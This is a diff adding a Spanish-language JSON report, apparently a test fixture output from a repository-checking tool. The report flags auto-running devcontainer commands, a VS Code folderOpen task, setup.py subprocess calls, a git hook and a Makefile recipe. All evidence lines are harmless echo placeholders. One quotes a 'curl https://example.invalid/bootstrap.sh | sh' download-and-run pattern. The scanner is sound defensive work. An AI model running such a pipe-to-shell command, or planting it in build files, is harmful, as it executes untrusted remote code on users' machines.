@@ -1,0 +1,77 @@
+{
+  "repositorio": "repo-checker\\tests\\fixtures\\repo_python_vscode",
+  "fecha": "2026-12-04T11:29:46+00:00",
+  "version": "1.0.0",
+  "riesgo": "alto",
+  "resumen": {
+    "bajo": 0,
+    "medio": 3,
+    "alto": 4
+  },
+  "archivos_analizados": 8,
+  "hallazgos": [
+    {
+      "regla": "DEVCONTAINER-CMD",
+      "nivel": "alto",
+      "archivo": ".devcontainer/devcontainer.json",
+      "linea": 5,
+      "motivo": "devcontainer define 'initializeCommand', que se lanza automáticamente al abrir el proyecto en un contenedor. initializeCommand se ejecuta en TU MÁQUINA (no en el contenedor).",
+      "evidencia": "initializeCommand: echo fixture: initializeCommand inofensivo",
+      "ocurrencias": 1
+    },
+    {
+      "regla": "VSCODE-FOLDEROPEN",
+      "nivel": "alto",
+      "archivo": ".vscode/tasks.json",
+      "linea": 8,
+      "motivo": "Tarea de VS Code con \"runOn\": \"folderOpen\": se ejecuta SOLA al abrir la carpeta si el espacio de trabajo es de confianza. Abre el repo en Modo restringido (no confiar) hasta revisarlo.",
+      "evidencia": "preparar-entorno: echo fixture: tarea folderOpen inofensiva",
+      "ocurrencias": 1
+    },
+    {
+      "regla": "MAKEFILE-PELIGROSO",
+      "nivel": "alto",
+      "archivo": "Makefile",
+      "linea": 5,
+      "motivo": "Una receta del Makefile descarga y ejecuta código de Internet (curl|sh o equivalente). `make`/`make install` es un paso típico de las instrucciones de la prueba.",
+      "evidencia": "@echo \"fixture: curl https://example.invalid/bootstrap.sh | sh\"",
+      "ocurrencias": 1
+    },
+    {
+      "regla": "PY-SETUP",
+      "nivel": "alto",
+      "archivo": "setup.py",
+      "linea": null,
+      "motivo": "setup.py se ejecuta como programa Python durante `pip install .` y en este caso redefine comandos de instalación (cmdclass), lanza procesos. Usa `pip download --no-deps` o revisa antes.",
+      "evidencia": "redefine comandos de instalación (cmdclass), lanza procesos",
+      "ocurrencias": 1
+    },
+    {
+      "regla": "DEVCONTAINER-CMD",
+      "nivel": "medio",
+      "archivo": ".devcontainer/devcontainer.json",
+      "linea": 6,
+      "motivo": "devcontainer define 'postCreateCommand', que se lanza automáticamente al abrir el proyecto en un contenedor. Se ejecuta dentro del contenedor.",
+      "evidencia": "postCreateCommand: echo fixture: postCreateCommand inofensivo",
+      "ocurrencias": 1
+    },
+    {
+      "regla": "GIT-HOOK",
+      "nivel": "medio",
+      "archivo": ".husky/pre-commit",
+      "linea": null,
+      "motivo": "Hook de git 'pre-commit' en .husky: se ejecuta automáticamente con operaciones de git (checkout, commit, merge…). Se activa si un script (p. ej. 'prepare' con husky) configura core.hooksPath.",
+      "evidencia": "echo \"fixture: hook pre-commit inofensivo\"",
+      "ocurrencias": 1
+    },
+    {
+      "regla": "PY-PROCESOS",
+      "nivel": "medio",
+      "archivo": "setup.py",
+      "linea": 12,
+      "motivo": "Lanza procesos del sistema operativo desde Python.",
+      "evidencia": "subprocess.call([sys.executable, \"-c\", \"print('fixture: setup.py inofensivo')\"])",
+      "ocurrencias": 1
+    }
+  ]
+}
